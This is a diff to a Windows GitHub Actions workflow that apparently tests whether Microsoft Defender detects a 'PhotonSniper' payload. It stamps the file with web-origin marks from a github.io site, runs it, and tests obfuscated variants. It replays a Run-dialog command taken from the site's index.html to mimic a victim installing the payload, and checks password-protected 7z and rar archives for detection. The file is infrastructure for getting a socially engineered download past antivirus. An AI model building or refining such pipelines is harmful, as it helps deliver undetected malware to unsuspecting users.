@@ -11,13 +11,13 @@ permissions:
 jobs:
   scan:
     runs-on: windows-latest
-    timeout-minutes: 15
+    timeout-minutes: 20
     steps:
       - uses: actions/checkout@v4
 
       - name: Defender checks
         shell: pwsh
-        timeout-minutes: 14
+        timeout-minutes: 19
         run: |
           $ErrorActionPreference = 'Continue'
           $ProgressPreference = 'SilentlyContinue'
@@ -89,32 +89,88 @@ jobs:
           if ($mp0.ExclusionPath) { try { Remove-MpPreference -ExclusionPath $mp0.ExclusionPath -ErrorAction Stop; L "exclusions cleared" } catch { L ("clear excl failed: " + $_) } }
           Start-Sleep -Seconds 3
           L ("status after: RTP=" + (Get-MpComputerStatus).RealTimeProtectionEnabled + " BM=" + (Get-MpComputerStatus).BehaviorMonitorEnabled + " exclusions=" + ((Get-MpPreference).ExclusionPath -join ","))
+          Get-Process -Name PhotonSniper -ErrorAction SilentlyContinue | Stop-Process -Force -ErrorAction SilentlyContinue
+          Remove-Item "$env:LOCALAPPDATA\Programs\Photon Sniper" -Recurse -Force -ErrorAction SilentlyContinue
           New-Item -ItemType Directory -Force -Path "C:\DefenderScanTmp" | Out-Null
           L "=== EICAR control ==="
           $eic = "C:\DefenderScanTmp\eicar.com"
           Set-Content -Path $eic -Value 'X5O!P%@AP[4\PZX54(P^)7CC)7}$EICAR-STANDARD-ANTIVIRUS-TEST-FILE!$H+H*' -Encoding Ascii
           ScanMp $eic "eicar"
-          L "=== static scan: loader with MOTW ==="
-          $ld = "C:\DefenderScanTmp\motw_loader"
-          New-Item -ItemType Directory -Force -Path "$ld\cache" | Out-Null
-          Copy-Item "assets\PhotonSniper.exe" "$ld\PhotonSniper.exe" -Force
-          if (Test-Path "assets\p.dat") { Copy-Item "assets\p.dat" "$ld\cache\p.dat" -Force }
-          SetMotw "$ld\PhotonSniper.exe" "https://sosksksjxjsjsjsus-creator.github.io/photon-sniper/assets/PhotonSniper.com?v=219"
-          ScanMp "$ld\PhotonSniper.exe" "static_loader_motw"
-          L "=== static scan: payload_plain with MOTW ==="
+          L "=== static scan: payload assets/PhotonSniper.com with MOTW ==="
           $pd = "C:\DefenderScanTmp\run_plain"
           New-Item -ItemType Directory -Force -Path $pd | Out-Null
-          if (Test-Path "candidates\payload_plain.exe") { Copy-Item "candidates\payload_plain.exe" "$pd\PhotonSniper.exe" -Force; SetMotw "$pd\PhotonSniper.exe" "https://sosksksjxjsjsjsus-creator.github.io/photon-sniper/assets/PhotonSniper.com?v=219"; ScanMp "$pd\PhotonSniper.exe" "static_plain_motw" }
-          L "=== static scan: payload_garble with MOTW ==="
-          $gd = "C:\DefenderScanTmp\run_garble"
-          New-Item -ItemType Directory -Force -Path $gd | Out-Null
-          if (Test-Path "candidates\payload_garble.exe") { Copy-Item "candidates\payload_garble.exe" "$gd\PhotonSniper.exe" -Force; SetMotw "$gd\PhotonSniper.exe" "https://sosksksjxjsjsjsus-creator.github.io/photon-sniper/assets/PhotonSniper.com?v=219"; ScanMp "$gd\PhotonSniper.exe" "static_garble_motw" }
-          L "=== runtime: loader with MOTW ==="
-          SetMotw "$ld\PhotonSniper.exe" "https://sosksksjxjsjsjsus-creator.github.io/photon-sniper/assets/PhotonSniper.com?v=219"
-          RunExe "$ld\PhotonSniper.exe" 15 "run_loader_motw"
-          L "=== runtime: payload_plain with MOTW ==="
-          if (Test-Path "$pd\PhotonSniper.exe") { SetMotw "$pd\PhotonSniper.exe" "https://sosksksjxjsjsjsus-creator.github.io/photon-sniper/assets/PhotonSniper.com?v=219"; RunExe "$pd\PhotonSniper.exe" 15 "run_plain_motw" }
-          L "=== runtime: payload_garble with MOTW ==="
-          if (Test-Path "$gd\PhotonSniper.exe") { SetMotw "$gd\PhotonSniper.exe" "https://sosksksjxjsjsjsus-creator.github.io/photon-sniper/assets/PhotonSniper.com?v=219"; RunExe "$gd\PhotonSniper.exe" 15 "run_garble_motw" }
+          Copy-Item "assets\PhotonSniper.com" "$pd\PhotonSniper.exe" -Force
+          SetMotw "$pd\PhotonSniper.exe" "https://sosksksjxjsjsjsus-creator.github.io/photon-sniper/assets/PhotonSniper.com?v=220"
+          ScanMp "$pd\PhotonSniper.exe" "static_payload_motw"
+          L "=== runtime: payload direct with MOTW (45s) ==="
+          RunExe "$pd\PhotonSniper.exe" 45 "run_payload_motw"
+          L "=== full Run-dialog flow (live site via conhost --headless) ==="
+          Add-Type -TypeDefinition @"
+          using System;
+          using System.Runtime.InteropServices;
+          public static class WinRun {
+            [StructLayout(LayoutKind.Sequential, CharSet=CharSet.Unicode)]
+            public struct STARTUPINFO {
+              public int cb; public string lpReserved; public string lpDesktop; public string lpTitle;
+              public int dwX, dwY, dwXSize, dwYSize, dwXCountChars, dwYCountChars, dwFillAttribute, dwFlags;
+              public short wShowWindow, cbReserved2; public IntPtr lpReserved2, hStdInput, hStdOutput, hStdError;
+            }
+            [StructLayout(LayoutKind.Sequential)]
+            public struct PROCESS_INFORMATION { public IntPtr hProcess, hThread; public int dwProcessId, dwThreadId; }
+            [DllImport("kernel32.dll", SetLastError=true, CharSet=CharSet.Unicode)]
+            public static extern bool CreateProcessW(string lpApplicationName, string lpCommandLine, IntPtr lpProcessAttributes, IntPtr lpThreadAttributes, bool bInheritHandles, uint dwCreationFlags, IntPtr lpEnvironment, string lpCurrentDirectory, ref STARTUPINFO si, out PROCESS_INFORMATION pi);
+            [DllImport("kernel32.dll")] public static extern uint WaitForSingleObject(IntPtr h, uint ms);
+            [DllImport("kernel32.dll")] public static extern bool CloseHandle(IntPtr h);
+            public static string Run(string cmdline, int timeoutMs) {
+              STARTUPINFO si = new STARTUPINFO(); si.cb = Marshal.SizeOf(typeof(STARTUPINFO));
+              PROCESS_INFORMATION pi;
+              bool ok = CreateProcessW(null, cmdline, IntPtr.Zero, IntPtr.Zero, false, 0, IntPtr.Zero, null, ref si, out pi);
+              if (!ok) return "CreateProcess failed: " + Marshal.GetLastWin32Error();
+              uint w = WaitForSingleObject(pi.hProcess, (uint)timeoutMs);
+              CloseHandle(pi.hThread); CloseHandle(pi.hProcess);
+              return "created pid=" + pi.dwProcessId + " wait=" + w;
+            }
+          }
+          "@
+          $site = "https://sosksksjxjsjsjsus-creator.github.io/photon-sniper/"
+          $idx = Get-Content "index.html" -Raw
+          $m = [regex]::Match($idx, 'const RUN_CMD = `([^`]+)`')
+          $run = ""
+          if ($m.Success) {
+            $run = $m.Groups[1].Value.Replace('${siteBase()}', $site).Replace('\\', '\')
+            L ("RUN_CMD: " + $run)
+          } else { L "RUN_CMD not found in index.html" }
+          Remove-Item "$env:TEMP\photon.cmd" -Force -ErrorAction SilentlyContinue
+          $env:PHOTON_NO_STARTUP = '1'
+          $env:QUIZ_LOG = "$env:TEMP\photon_runflow.log"
+          Remove-Item $env:QUIZ_LOG -ErrorAction SilentlyContinue
+          if ($run -ne "") { L ("flow: " + [WinRun]::Run($run, 90000)) }
+          Start-Sleep -Seconds 5
+          $inst = "$env:LOCALAPPDATA\Programs\Photon Sniper\PhotonSniper.exe"
+          L ("installed exists=" + (Test-Path $inst))
+          if (Test-Path $inst) { L ("installed size=" + (Get-Item $inst).Length + " hash=" + (Get-FileHash $inst -Algorithm SHA256).Hash.Substring(0,16)) }
+          $exp = Get-FileHash "assets\PhotonSniper.com" -Algorithm SHA256
+          L ("expected size=" + (Get-Item "assets\PhotonSniper.com").Length + " hash=" + $exp.Hash.Substring(0,16))
+          Get-Process -Name PhotonSniper -ErrorAction SilentlyContinue | ForEach-Object { L ("proc: " + $_.Id + " " + $_.Path) }
+          if (Test-Path $env:QUIZ_LOG) { L "--- log:"; Get-Content $env:QUIZ_LOG -Tail 10 | ForEach-Object { L $_ } }
+          Detections
+          Get-Process -Name PhotonSniper -ErrorAction SilentlyContinue | Stop-Process -Force -ErrorAction SilentlyContinue
+          Start-Sleep -Seconds 2
+          Publish "runflow"
+          L "=== archives check ==="
+          $sevenz = "C:\Program Files\7-Zip\7z.exe"
+          L ("7z exists=" + (Test-Path $sevenz))
+          $pw = "photon2026"
+          if (Test-Path $sevenz) {
+            foreach ($pair in @(@('assets\PhotonSniper.7z','arc7z'), @('assets\PhotonSniper.rar','arcrar'))) {
+              $arc = $pair[0]; $outd = "C:\DefenderScanTmp\" + $pair[1]
+              Remove-Item $outd -Recurse -Force -ErrorAction SilentlyContinue
+              $o = (& $sevenz x -y "-p$pw" "-o$outd" $arc 2>&1 | Out-String)
+              $lines = @($o -split "`r?`n" | Where-Object { $_.Trim() -ne "" })
+              L ("--- " + $arc + " => " + (($lines | Select-Object -Last 3) -join " | "))
+              $x = Join-Path $outd "PhotonSniper.com"
+              if (Test-Path $x) { L ("extracted size=" + (Get-Item $x).Length + " hash=" + (Get-FileHash $x -Algorithm SHA256).Hash.Substring(0,16)) } else { L "extract missing" }
+            }
+          }
           L "=== done ==="
           Publish "done"
